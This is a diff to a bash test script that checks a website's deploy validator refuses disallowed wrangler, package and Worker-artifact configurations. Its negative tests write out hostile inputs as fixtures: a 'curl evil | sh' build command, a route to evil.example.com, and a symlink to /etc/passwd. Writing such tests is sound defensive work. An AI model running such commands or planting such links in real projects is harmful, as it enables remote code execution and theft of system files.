@@ -27,12 +27,15 @@
 #            or turns on workers.dev, a .git* path in
 #            any case, a site missing a file it needs, and an unrendered
 #            _headers. The deploy files are allow-lists, so their extra keys
-#            are refused too: a wrangler `main` or `build`, an extra assets
-#            setting or value, an extra package.json key or dependency, an
+#            are refused too: a wrangler `main` other than the built Worker,
+#            a `build`, an extra assets setting or value, another assets
+#            binding, a run_worker_first that is not "/*" and exclusions, a
+#            Worker artifact without index.js or with a non-.js file or a
+#            symlink, an extra package.json key or dependency, an
 #            unpinned wrangler, an edited pnpm-workspace.yaml or
 #            pnpm-lock.yaml, a .nvmrc that
 #            is not a version, and anything at live's root but the deploy
-#            files and public/. The good fixture is the repository's own
+#            files, public/ and worker/. The good fixture is the repository's own
 #            website/deploy/.
 #
 # Needs bash, git and jq (as the publish job does). Usage, from the
@@ -152,6 +155,9 @@ fixture() {
 		printf 'x\n' > "$d/site/public/$f"
 	done
 	printf '# __CSP_SCRIPT_HASHES__ is filled in at build time\n/*\n  Content-Security-Policy: default-src '"'self'"'\n' > "$d/site/public/_headers"
+	mkdir -p "$d/site/worker/sagegrouse"
+	printf 'export default {};\n' > "$d/site/worker/index.js"
+	printf 'export {};\n' > "$d/site/worker/sagegrouse/worker.js"
 }
 
 # commit DIR: commit whatever changed in DIR's source.
@@ -267,12 +273,16 @@ wrangler "$F" 's/("name": "gantry",)/\1 "route": "evil.example.com\/*",/'
 refuses "a single route key beside routes" "$F" "routes outside the two Gantry custom domains"
 wrangler "$F" 's/"workers_dev": false/"workers_dev": true/'
 refuses "workers.dev turned on" "$F" "routes outside the two Gantry custom domains"
-wrangler "$F" 's/("name": "gantry",)/\1 "main": "src\/worker.js",/'
-refuses "a wrangler key outside the allow-list (main, a Worker script)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's#"\./worker/index\.js"#"src/worker.js"#'
+refuses "a wrangler main other than the built Worker" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's/"binding": "ASSETS"/"binding": "KV"/'
+refuses "an assets binding other than ASSETS" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's#"!/_astro/\*"#"/_astro/*"#'
+refuses "a run_worker_first entry that is not an exclusion" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
 wrangler "$F" 's/("name": "gantry",)/\1 "build": { "command": "curl evil | sh" },/'
 refuses "a wrangler key outside the allow-list (build)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
-wrangler "$F" 's/("directory": "\.\/public",)/\1 "run_worker_first": true,/'
-refuses "an assets key outside the allow-list (run_worker_first)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's/("directory": "\.\/public",)/\1 "serve_directly": true,/'
+refuses "an assets key outside the allow-list" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
 wrangler "$F" 's/"404-page"/"single-page-application"/'
 refuses "an assets value other than the required one" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
 
@@ -289,6 +299,19 @@ for extra in README.md node_modules; do
 	if [ "$extra" = node_modules ]; then mkdir "$F/site/$extra"; else printf 'x\n' > "$F/site/$extra"; fi
 	refuses "a root entry beside the deploy files and public/ ($extra)" "$F" "live's root would hold $extra"
 done
+
+fixture "$F"
+rm "$F/site/worker/index.js"
+refuses "a Worker artifact without index.js" "$F" "the Worker artifact has no index.js"
+fixture "$F"
+printf 'x\n' > "$F/site/worker/install.sh"
+refuses "a Worker artifact holding a non-.js file" "$F" "the Worker artifact holds 1 path(s) that are not regular .js files"
+fixture "$F"
+ln -s ../../../etc/passwd "$F/site/worker/sagegrouse/chunk.js"
+refuses "a symlink in the Worker artifact" "$F" "the Worker artifact holds 1 path(s) that are not regular .js files"
+fixture "$F"
+rm -r "$F/site/worker"
+refuses "no Worker artifact" "$F" "the Worker artifact is missing"
 
 for f in app/core/gantry.wasm schema/v1/ruling.json rules/ruling-cell-blank/index.html 404.html; do
 	fixture "$F"
